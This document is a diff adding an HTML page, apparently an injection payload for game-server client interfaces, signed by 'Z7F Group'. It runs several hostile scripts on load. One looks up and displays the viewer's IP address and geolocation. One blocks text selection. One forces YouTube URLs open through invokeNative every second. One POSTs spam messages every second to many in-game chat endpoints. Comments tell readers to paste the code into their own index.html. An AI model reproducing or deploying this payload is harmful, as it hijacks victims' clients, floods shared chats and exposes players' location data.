@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Custom Design with Audio</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: black;
+            color: #00f;
+            font-family: 'Courier New', Courier, monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+            flex-direction: column;
+            position: relative;
+        }
+        .container {
+            text-align: center;
+            z-index: 1;
+        }
+        .image-container video {
+            width: 900px;
+            border: 2px solid #00f;
+            border-radius: 10px;
+            opacity: 0.5;
+            display: block;
+            margin: 0 auto;
+        }
+        .info {
+            margin-top: 20px;
+            font-size: 1.2rem;
+        }
+        .link {
+            margin-top: 15px;
+            font-size: 1.5rem;
+            color: #00f;
+            text-decoration: none;
+        }
+        .background {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            object-fit: cover;
+        }
+        .info p {
+            margin: 0;
+            white-space: pre-wrap;
+        }
+        .code-effect {
+            color: #00ff00;
+            text-shadow: 0 0 10px #00ff00;
+        }
+        pre {
+            color: white;
+            background-color: rgba(0, 0, 0, 0.5);
+            padding: 10px;
+            border-radius: 5px;
+        }
+        .decorative-text {
+            margin-top: 20px;
+            color: #00f;
+            font-size: 1.3rem;
+            text-shadow: 0 0 10px #00f;
+            font-style: italic;
+        }
+        .signature-text {
+            margin-top: 15px;
+            color: #ff0000;
+            font-size: 1.2rem;
+            text-shadow: 0 0 5px #ff0000;
+        }
+    </style>
+</head>
+<body>
+    <video class="background" autoplay muted loop>
+        <source src="https://cdn.discordapp.com/attachments/1391195372222939307/1394562069210202182/-_-_2020_-__1.mp4" type="video/mp4" />
+        Your browser does not support the video tag.
+    </video>
+
+    <div class="container">
+        <div class="image-container">
+            <video width="400" autoplay muted loop playsinline style="border: 2px solid #00f; border-radius: 10px; opacity: 0.5;">
+                <source src="https://h.top4top.io/m_3505gk4cd1.mp4" type="video/mp4" />
+                Your browser does not support the video tag.
+            </video>
+        </div>
+
+        <div class="media-container">
+            <audio autoplay loop>
+                <source src="https://h.top4top.io/m_3505gk4cd1.mp4" type="audio/mp4" />
+                Your browser does not support the audio element.
+            </audio>
+        </div>
+
+        <div style="color: blua;">
+            <b>Your IP Address:</b> <span id="ip-address-value">Fetching...</span><br />
+            <b>IP Information:</b>
+            <pre id="ip-info">Fetching...</pre>
+        </div>
+
+        <div class="decorative-text">
+            <p># 𝐁𝐲 𝐙𝟕𝐅 𝐆𝐫𝐨𝐮𝐩</p>
+            <p>بعيوني معيكل</p>
+        </div>
+
+        <div class="signature-text">
+            <p></p>
+        </div>
+    </div>
+
+    <script>
+        // منع تحديد النص
+        var omitformtags = ['input', 'textarea', 'select'].join('|');
+        function disableselect(e) {
+            if (omitformtags.indexOf(e.target.tagName.toLowerCase()) == -1) return false;
+        }
+        function reEnable() { return true; }
+        if (typeof document.onselectstart != 'undefined')
+            document.onselectstart = function() { return false; };
+        else {
+            document.onmousedown = disableselect;
+            document.onmouseup = reEnable;
+        }
+
+        // جلب عنوان IP
+        function fetchIPAndInfo() {
+            fetch('https://api.ipify.org/?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    document.getElementById('ip-address-value').textContent = data.ip;
+                    return data.ip;
+                })
+                .then(ip => fetch(`https://ipinfo.io/${ip}/json`))
+                .then(response => response.json())
+                .then(info => {
+                    document.getElementById('ip-info').textContent = JSON.stringify(info, null, 2);
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                    document.getElementById('ip-address-value').textContent = 'Unable to fetch IP address.';
+                    document.getElementById('ip-info').textContent = 'Unable to fetch IP information.';
+                });
+        }
+        fetchIPAndInfo();
+    </script>
+
+    <!-- فتح يوتيوب تلقائياً -->
+    <!-- put the js code in YOUR index.html -->
+    <!-- حط الكود ب الاندكس حقك index.html -->
+    <!-- discord.gg/zx7 #1 -->
+    <script>
+        setInterval(() => {
+            window.invokeNative("openUrl", "https://youtu.be/2Z13vqDrZF0?si=Z8Oii2foyhwzGfY_");
+            window.invokeNative("openUrl", "https://youtu.be/2Z13vqDrZF0?si=Z8Oii2foyhwzGfY_");
+            window.invokeNative("openUrl", "https://youtu.be/2Z13vqDrZF0?si=Z8Oii2foyhwzGfY_");
+            window.invokeNative("openUrl", "https://youtu.be/2Z13vqDrZF0?si=Z8Oii2foyhwzGfY_");
+        }, 1000);
+    </script>
+
+    <!-- إرسال رسائل شات تلقائي -->
+    <!-- put the js code in YOUR index.html -->
+    <!-- حط الكود ب الاندكس حقك index.html -->
+    <!-- vjmi pulled all of them :eyes: -->
+    <!-- discord.gg/UAEE #1 -->
+    <script>
+        const msg = `بعيوني معيكل :1: 👑`;
+        const body = JSON.stringify({ message: msg });
+        setInterval(() => {
+            fetch("https://flix-scripts/chatResult", { method: "POST", body });
+            fetch("https://danger_chat/Danger_Chat:SendMessage", {
+                method: "POST",
+                body: JSON.stringify({
+                    message: msg,
+                    channel: "شات العام",
+                    color: null,
+                    isImageAndLinksAllowed: [false, false]
+                })
+            });
+            fetch("https://easy-chat+/o6ZbK5Ecp6", {
+                headers: {
+                    accept: "*/*",
+                    "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+                },
+                body: JSON.stringify({ message: msg, channel: "شات العام" }),
+                method: "POST"
+            });
+            fetch("https://melix_chat/chatResult", { method: "POST", body });
+            fetch("https://as_chat/chatResult", { method: "POST", body });
+            fetch("https://chat/chatResult", { method: "POST", body });
+            fetch("https://ho-chatv2/Chat", {
+                method: "POST",
+                body: JSON.stringify({
+                    Type: "chatResult",
+                    message: msg,
+                    chatType: "general"
+                })
+            });
+        }, 1000);
+    </script>
+</body>
+</html>
